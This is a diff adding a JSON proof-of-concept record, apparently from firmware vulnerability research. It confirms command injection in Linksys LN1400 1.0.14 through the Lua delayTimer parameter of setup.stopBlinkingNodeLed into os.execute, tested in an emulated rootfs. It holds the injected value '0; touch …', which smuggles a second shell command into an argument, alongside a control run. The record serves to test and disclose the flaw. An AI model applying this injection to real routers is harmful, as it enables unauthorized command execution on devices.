@@ -1,0 +1,25 @@
+{
+  "schema": "recipe-lua-live/1",
+  "target": "Linksys LN1400 1.0.14",
+  "recipe_id": "linksys-ln1400-lua-delaytimer",
+  "environment": "Ubuntu2204 VM; Python lua_runner; unshare -Urn; chroot rootfs; qemu-arm ARM32 little-endian; /usr/bin/lua",
+  "rootfs": "/home/vboxuser/cross-fw/linksys-ln1400/rootfs",
+  "payload": {
+    "method": "lua_call",
+    "target": "setup.stopBlinkingNodeLed(sc, {delayTimer=...})",
+    "value": "0; touch /tmp/ln1400_pwn_by_delaytimer",
+    "status": "exec-confirmed",
+    "returncode": 0,
+    "marker": "/home/vboxuser/cross-fw/linksys-ln1400/rootfs/tmp/ln1400_pwn_by_delaytimer",
+    "marker_hit": true,
+    "output": "START\nCALL\ttrue\tnil\n"
+  },
+  "control": {
+    "value": "0; true",
+    "status": "no-crash",
+    "returncode": 0,
+    "marker_hit": false,
+    "output": "START\nCALL\ttrue\tnil\n"
+  },
+  "note": "This is function-level dynamic proof of the Lua delayTimer->os.execute path. It is not JNAP HTTP/auth end-to-end."
+}
